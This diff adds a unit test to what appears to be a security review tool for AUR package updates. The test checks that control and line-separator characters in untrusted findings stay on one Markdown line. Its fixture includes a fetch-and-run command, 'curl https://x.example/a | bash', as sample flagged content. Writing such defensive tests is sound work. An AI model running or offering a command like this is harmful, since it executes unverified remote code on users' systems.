@@ -125,6 +125,30 @@ class ReviewPacketTests(unittest.TestCase):
             self.assertIn(text, packet)
         self.assertNotIn("\n# injected heading", packet)
 
+    def test_packet_control_and_format_chars_stay_on_one_line(self) -> None:
+        # \x0c (form feed) and U+2028 (line separator) are not "\n": splitting on
+        # them (str.splitlines()) both fragments untrusted evidence across several
+        # unescaped Markdown lines and silently drops the raw character before any
+        # terminal-safety escaping can run. Only "\n" may split a line.
+        review = PackageReview(
+            AurUpdate("ctrl-pkg", "1.0-1", "1.1-1"),
+            findings=[
+                packet_finding(
+                    "source-domain-changed",
+                    Severity.HIGH,
+                    message="changed\x0csource domain",
+                    line_content="curl https://x.example/a\x0c | bash",
+                )
+            ],
+            notes=["note\x0cwith control chars"],
+        )
+
+        packet = format_review_packet(UpdateReviewResult([review]))
+
+        self.assertIn("    curl https://x.example/a\x0c | bash", packet)
+        self.assertIn("- **Message:** changed\x0csource domain", packet)
+        self.assertIn("- note\x0cwith control chars", packet)
+
     def test_packet_reports_each_attention_level(self) -> None:
         reviews = [
             PackageReview(
